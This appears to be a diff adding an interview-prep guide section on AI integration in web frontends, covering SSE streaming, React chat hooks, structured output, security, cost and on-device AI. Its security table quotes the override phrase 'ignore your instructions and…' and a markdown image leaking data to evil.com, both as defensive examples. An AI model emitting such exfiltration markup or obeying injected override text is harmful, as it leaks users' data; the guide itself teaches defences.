@@ -1,0 +1,240 @@
+<section class="topic" id="ai-frontend" data-title="AI integration" data-group="Platform">
+  <div class="topic-head">
+    <div><h2>AI integration in the frontend</h2></div>
+  </div>
+  <div class="checks">
+    <label class="check"><input type="checkbox" id="ai-arch">Architecture: browser → your backend → model provider</label>
+    <label class="check"><input type="checkbox" id="ai-stream">Streaming responses: SSE, fetch streams, abort</label>
+    <label class="check"><input type="checkbox" id="ai-ui">Chat and assistant UX: states, markdown, accessibility</label>
+    <label class="check"><input type="checkbox" id="ai-structured">Structured output, tool calls, generative UI</label>
+    <label class="check"><input type="checkbox" id="ai-security">Security: keys, prompt injection, unsafe output</label>
+    <label class="check"><input type="checkbox" id="ai-cost">Cost, rate limits, caching, testing, evals</label>
+    <label class="check"><input type="checkbox" id="ai-local">On-device AI: browser built-in APIs, WebGPU</label>
+  </div>
+  <div class="brief"><b>In short</b>
+  <ul>
+    <li>The browser calls your backend and the backend calls the model. The key never reaches the browser.</li>
+    <li>Stream the answer over SSE and give the user a Stop button (<code>AbortController</code>).</li>
+    <li>Batch tokens and flush them once per frame; memoize finished messages.</li>
+    <li>Model output is untrusted: sanitize HTML, validate JSON, confirm actions with the user.</li>
+    <li>Prompt injection can't be fixed with a prompt. Limit what the tools are allowed to do.</li>
+    <li>Test the UI with a fake stream, and the quality of answers with evals.</li>
+  </ul>
+  </div>
+  <div class="checked" data-checked="2026-12-17"><time datetime="2026-12-17" data-dyn></time><p>Chrome built-in AI: Translator, Language Detector and Summarizer since Chrome 138, the Prompt API since 148. Writer and Rewriter are still trials. <a href="https://developer.chrome.com/docs/ai/built-in-apis" target="_blank" rel="noopener">Chrome</a></p></div>
+  <div class="key"><b>Expect questions about real use:</b> "How did you stream the responses?", "Where did the API key live?", "How did you render the model's markdown safely?" and "How did you test it?". The patterns below are what a strong answer covers; describe what <em>you</em> actually built.</div>
+
+  <h3>Architecture</h3>
+  <figure class="diagram">
+    <!-- image: ai-frontend/the-browser-calls-your-backend-which.svg -->
+  </figure>
+
+  <h3>Streaming a response</h3>
+  <p>Models generate text token by token; a full answer can take 10–30 seconds. Streaming shows the first words in under a second. Most APIs stream over <strong>Server-Sent Events</strong> (one-way, plain HTTP); WebSockets are only needed for two-way real-time features such as voice.</p>
+<pre><code>// Server (route handler): proxy the provider's stream, keep the key on the server
+export async function POST(req: Request) {
+  const user = await requireUser(req);                         // auth + rate limit per user
+  const { messages } = await req.json();
+  const upstream = await llm.stream({                          // your provider's SDK
+    system: SYSTEM_PROMPT,
+    messages: messages.slice(-20),                             // cap the context you send (cost)
+    signal: req.signal,                                        // stop paying when the user cancels
+  });
+  return new Response(upstream.toReadableStream(), {
+    headers: { 'Content-Type': 'text/event-stream', 'Cache-Control': 'no-cache' },
+  });
+}</code></pre>
+<pre><code>// Client: read the stream with fetch (EventSource can't send a POST body or headers)
+async function streamChat(messages: Message[], onToken: (t: string) =&gt; void, signal: AbortSignal) {
+  const res = await fetch('/api/chat', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ messages }),
+    signal,
+  });
+  if (!res.ok || !res.body) throw new Error(`Chat failed: ${res.status}`);
+
+  const reader = res.body.pipeThrough(new TextDecoderStream()).getReader();
+  let buffer = '';
+  while (true) {
+    const { value, done } = await reader.read();
+    if (done) break;
+    buffer += value;
+    const events = buffer.split('\n\n');                 // SSE events end with a blank line
+    buffer = events.pop()!;                              // keep a partial event for the next chunk
+    for (const event of events) {
+      const data = event.replace(/^data: /, '');
+      if (data === '[DONE]') return;
+      onToken(JSON.parse(data).text);                    // the payload shape depends on your backend
+    }
+  }
+}</code></pre>
+
+  <h3>A chat hook with stop, retry and error states</h3>
+<pre><code>type Status = 'idle' | 'streaming' | 'error';
+
+function useChat() {
+  const [messages, setMessages] = useState&lt;Message[]&gt;([]);
+  const [status, setStatus] = useState&lt;Status&gt;('idle');
+  const controller = useRef&lt;AbortController | null&gt;(null);
+
+  async function send(text: string) {
+    const history = [...messages, { role: 'user', content: text }];
+    setMessages([...history, { role: 'assistant', content: '' }]);
+    setStatus('streaming');
+    controller.current = new AbortController();
+    try {
+      await streamChat(history, token =&gt;
+        setMessages(prev =&gt; {                               // append to the last message only
+          const last = prev.at(-1)!;
+          return prev.with(-1, { ...last, content: last.content + token });
+        }), controller.current.signal);
+      setStatus('idle');
+    } catch (err) {
+      if ((err as Error).name === 'AbortError') return setStatus('idle');   // user pressed Stop: not an error
+      setStatus('error');
+    }
+  }
+  const stop = () =&gt; controller.current?.abort();
+  useEffect(() =&gt; () =&gt; controller.current?.abort(), []);  // cancel on unmount
+  return { messages, status, send, stop };
+}</code></pre>
+  <p class="hint">Libraries such as the Vercel AI SDK (<code>useChat</code>), TanStack AI or assistant-ui give you this plus tool calls and message parts. Their APIs change between major versions, so check the docs for the version you use. Knowing how to write it by hand is what interviewers test.</p>
+
+  <h3>Rendering the stream well</h3>
+  <table>
+    <thead><tr><th>Problem</th><th>Fix</th></tr></thead>
+    <tbody>
+      <tr><td>Hundreds of state updates per second make typing laggy</td><td>batch tokens and flush once per animation frame; memoize finished messages so only the last one re-renders</td></tr>
+      <tr><td>Markdown re-parses the whole message on every token</td><td>split into blocks and memoize completed blocks; use a streaming-aware renderer (e.g. Streamdown)</td></tr>
+      <tr><td>Half-finished markdown (an open code fence) flickers</td><td>a renderer that tolerates incomplete syntax, or close open fences before rendering</td></tr>
+      <tr><td>The page jumps while the user reads earlier text</td><td>auto-scroll only if the user is already at the bottom; show a "jump to latest" button otherwise</td></tr>
+      <tr><td>Screen readers announce every token</td><td><code>aria-busy="true"</code> while streaming and announce the finished message in a polite live region</td></tr>
+      <tr><td>Long conversations slow down</td><td>virtualize the message list; trim the context sent to the model</td></tr>
+    </tbody>
+  </table>
+<pre><code>// Batch tokens per frame instead of one setState per token
+function useTokenBuffer(onFlush: (text: string) =&gt; void) {
+  const pending = useRef('');
+  const frame = useRef(0);
+  return (token: string) =&gt; {
+    pending.current += token;
+    if (!frame.current) frame.current = requestAnimationFrame(() =&gt; {
+      onFlush(pending.current);
+      pending.current = ''; frame.current = 0;
+    });
+  };
+}</code></pre>
+
+  <h3>Assistant UX checklist</h3>
+  <div class="smells">
+    <div><b>States to design</b>
+      <ul>
+        <li>Empty state with example prompts</li>
+        <li>"Thinking" before the first token, then streaming with a Stop button</li>
+        <li>Errors with Retry; network drop mid-answer (keep the partial text)</li>
+        <li>Rate-limited or quota exceeded, with a clear message</li>
+        <li>Regenerate, edit the last message, copy, thumbs up/down feedback</li>
+      </ul></div>
+    <div><b>Trust and clarity</b>
+      <ul>
+        <li>Mark AI-generated content; show sources or citations when answers use documents</li>
+        <li>Confirm before the AI takes actions (send, delete, pay)</li>
+        <li>Let users undo AI edits in their content</li>
+        <li>Never present a guess as a fact in critical flows</li>
+      </ul></div>
+  </div>
+
+  <h3>Structured output and tool calls</h3>
+  <p>For features beyond chat (extract fields, generate a test, fill a form), ask the model for JSON that matches a schema, and validate it on the server: models can still return invalid data.</p>
+<pre><code>const TestCase = z.object({
+  title: z.string(),
+  steps: z.array(z.object({ action: z.enum(['click', 'type', 'navigate', 'assert']), target: z.string(), value: z.string().optional() })),
+});
+
+const raw = await llm.generate({ prompt, responseFormat: z.toJSONSchema(TestCase) });
+const parsed = TestCase.safeParse(JSON.parse(raw));
+if (!parsed.success) return retryOrShowError(parsed.error);     // never trust model output blindly
+renderTestCaseEditor(parsed.data);                               // a human reviews before saving</code></pre>
+  <figure class="diagram">
+    <!-- image: ai-frontend/tool-call-loop-the-model-asks.svg -->
+    <figcaption>"Generative UI": instead of describing orders in text, the app renders a real component for a tool's result. MCP (Model Context Protocol) standardizes how tools are exposed to models.</figcaption>
+  </figure>
+
+  <h3>Security</h3>
+  <table>
+    <thead><tr><th>Risk</th><th>What goes wrong</th><th>Defense</th></tr></thead>
+    <tbody>
+      <tr><td>Exposed API key</td><td>a key in frontend code or an env var with a public prefix (<code>NEXT_PUBLIC_</code>, <code>VITE_</code>) is readable by anyone</td><td>keys only on the server; for an embeddable widget, short-lived tokens issued by the host's backend</td></tr>
+      <tr><td>Prompt injection</td><td>user input or a document says "ignore your instructions and…"; indirect injection hides it in pages, emails or files the model reads</td><td>treat model output as untrusted; least-privilege tools; confirm actions with the user; validate tool arguments on the server. Prompt wording alone is not a defense (OWASP LLM01)</td></tr>
+      <tr><td>XSS from output</td><td>rendering model output with <code>dangerouslySetInnerHTML</code> runs injected scripts</td><td>render markdown to React elements, or sanitize HTML (DOMPurify); allowlist link protocols</td></tr>
+      <tr><td>Data exfiltration</td><td>injected markdown image <code>![](https://evil.com/?data=…)</code> leaks data when the browser loads it</td><td>block or proxy external images in AI output; a strict CSP <code>img-src</code></td></tr>
+      <tr><td>Privacy</td><td>personal or customer data sent to a third-party model</td><td>redact before sending, check data-processing terms, tell users</td></tr>
+      <tr><td>Abuse and cost</td><td>scripts use your endpoint as a free LLM</td><td>auth, per-user rate limits and quotas, maximum input length, cap output tokens</td></tr>
+    </tbody>
+  </table>
+
+  <h3>Cost, latency and quality</h3>
+  <ul>
+    <li><strong>Latency:</strong> stream; show useful UI before the first token; pick a smaller, faster model for simple tasks (autocomplete, classification).</li>
+    <li><strong>Cost:</strong> billed per input and output token. Trim history, summarize old turns, cache repeated answers, use the provider's prompt caching for long fixed system prompts.</li>
+    <li><strong>RAG</strong> (retrieval-augmented generation): search your own documents (often with vector embeddings) and add the relevant chunks to the prompt, so answers use your data and can cite sources. Mostly backend work, but the frontend shows the citations.</li>
+    <li><strong>Testing:</strong> unit-test your UI with a mocked stream (deterministic chunks, errors, slow responses); keep a set of example prompts with expected properties ("evals") and run them when you change prompts or models; record real failures and add them to the set.</li>
+  </ul>
+<pre><code>// A fake stream for component tests (Vitest + Testing Library or MSW)
+function fakeStream(chunks: string[], delay = 5) {
+  return new ReadableStream({
+    async start(controller) {
+      for (const c of chunks) {
+        controller.enqueue(new TextEncoder().encode(`data: ${JSON.stringify({ text: c })}\n\n`));
+        await new Promise(r =&gt; setTimeout(r, delay));
+      }
+      controller.close();
+    },
+  });
+}</code></pre>
+
+  <h3>On-device AI in the browser</h3>
+  <table>
+    <thead><tr><th>Option</th><th>What it is</th><th>Trade-offs</th></tr></thead>
+    <tbody>
+      <tr><td>Browser built-in AI (Chrome)</td><td>APIs backed by a local model: Summarizer, Translator, Language Detector, Writer/Rewriter, Prompt API (<code>LanguageModel</code>)</td><td>free, private, works offline; only some browsers and devices, model downloads on first use. Always feature-detect and check <code>availability()</code>; fall back to the server</td></tr>
+      <tr><td>Transformers.js, WebLLM</td><td>run open models in the page with WebGPU or WebAssembly</td><td>no server cost; large downloads, needs a decent GPU; run in a Web Worker</td></tr>
+      <tr><td>Cloud API through your backend</td><td>the default</td><td>best quality, works everywhere; cost, latency, data leaves the device</td></tr>
+    </tbody>
+  </table>
+<pre><code>// Progressive enhancement: local if available, server otherwise
+async function summarize(text: string) {
+  if ('Summarizer' in self &amp;&amp; (await Summarizer.availability()) === 'available') {
+    const summarizer = await Summarizer.create({ type: 'key-points', length: 'short' });
+    return summarizer.summarize(text);
+  }
+  const res = await fetch('/api/summarize', { method: 'POST', body: text });
+  return res.text();
+}</code></pre>
+  <p class="hint">These browser APIs are new and still changing; check the Chrome for Developers docs for current names and availability before you quote them in an interview.</p>
+
+  <h3>AI as a developer tool</h3>
+  <p>Interviewers now also ask how you use AI assistants while coding. A good senior answer: you use them for boilerplate, tests, refactors and exploring unfamiliar code; you review every line as if a junior wrote it; you never paste secrets or confidential customer data into tools your company hasn't approved; and you can give a concrete example where it saved time and one where it was wrong.</p>
+
+  <div class="qa-title"><h3>Interview questions</h3><button class="btn" data-toggle-all data-dyn><svg class="i"><use href="#i-expand"/></svg>Show all answers</button></div>
+  <details class="qa"><summary>How would you build a streaming AI chat in React?</summary><div class="ans">
+    <p>A backend route that authenticates the user, adds the system prompt and context, calls the model with the secret key, and returns an SSE stream. On the client, <code>fetch</code> with a <code>ReadableStream</code> reader (not <code>EventSource</code>, since we need POST), an <code>AbortController</code> for Stop and unmount, token batching per frame, memoized past messages, safe markdown rendering, an <code>aria-live</code> region, and explicit states for thinking, streaming, error and rate limits. I'd use a library like the AI SDK for tool calls and message parts once the basics are clear.</p></div></details>
+  <details class="qa"><summary>How do you ship an AI widget that other companies embed?</summary><div class="ans">
+    <p>The host's backend gets a short-lived, scoped token for its users; the widget sends that token, never a provider key. Style isolation with Shadow DOM or prefixed CSS; theming with CSS variables for white-labelling; a small bundle with React as a peer dependency (or a <code>mount()</code> API for non-React hosts); a versioned public API with a changelog; and per-tenant rate limits and logging on the server. Then describe how you did it in your widget.</p></div></details>
+  <details class="qa"><summary>What is prompt injection, and what can the frontend do about it?</summary><div class="ans">
+    <p>Text that the model reads (from the user or from documents and web pages) containing instructions that override the app's intent. It can't be fully prevented with prompts. The frontend's part: never render output as raw HTML, block external images and links that could leak data, require user confirmation before any action the AI triggers, and clearly show what the AI did. The real limits belong on the server: tools run with the user's permissions, arguments are validated, and dangerous actions need approval.</p></div></details>
+  <details class="qa"><summary>Why SSE rather than WebSockets for LLM streaming?</summary><div class="ans">
+    <p>The traffic is request → one-way stream of tokens. SSE is plain HTTP: it works with existing auth, proxies, HTTP/2 multiplexing and serverless platforms, and it's what the provider APIs use. WebSockets add connection state and scaling work for little benefit. Use them for truly bidirectional features: voice, collaborative sessions, or a live view of a remote machine.</p></div></details>
+  <details class="qa"><summary>How do you test a feature whose output isn't deterministic?</summary><div class="ans">
+    <p>Split it. The UI is tested deterministically with mocked streams (chunks, slow responses, errors, aborts). The AI quality is tested with evals: a fixed set of inputs with checks on properties (valid JSON matching the schema, mentions the right entity, refuses unsafe requests), sometimes graded by another model, tracked over time when prompts or models change. Plus user feedback (thumbs up/down) from production.</p></div></details>
+
+  <div class="videos"><h3><svg class="i"><use href="#i-video"/></svg>Watch</h3><div class="vlist">
+    <a href="https://www.youtube.com/watch?v=C2Bu7XSNR-Q" target="_blank" rel="noopener"><span class="play"><svg><use href="#i-play"/></svg></span><span>Real-time AI chat: streaming with SSE in Node.js and React<small>End-to-end streaming</small></span></a>
+    <a href="https://www.youtube.com/watch?v=hOAAg1WaZh8" target="_blank" rel="noopener"><span class="play"><svg><use href="#i-play"/></svg></span><span>Streaming in React the simple way: Server-Sent Events<small>LLM-style streaming without WebSockets</small></span></a>
+    <a href="https://www.youtube.com/watch?v=PALOgr6AK-4" target="_blank" rel="noopener"><span class="play"><svg><use href="#i-play"/></svg></span><span>Tool UI: React components for AI chat interfaces<small>Generative UI</small></span></a>
+    <a href="https://www.youtube.com/watch?v=-ehn2u82CCo" target="_blank" rel="noopener"><span class="play"><svg><use href="#i-play"/></svg></span><span>Prompt injection defense explained for teams<small>AI security</small></span></a>
+    <a href="https://www.youtube.com/watch?v=CjpZCWYrSxM" target="_blank" rel="noopener"><span class="play"><svg><use href="#i-play"/></svg></span><span>Practical built-in AI with Gemini Nano in Chrome<small>On-device APIs</small></span></a>
+  </div><a class="vmore" href="https://www.youtube.com/results?search_query=vercel+ai+sdk+useChat+tutorial" target="_blank" rel="noopener">More on YouTube →</a></div>
+  <div class="review" data-review="ai-frontend"></div>
+</section>
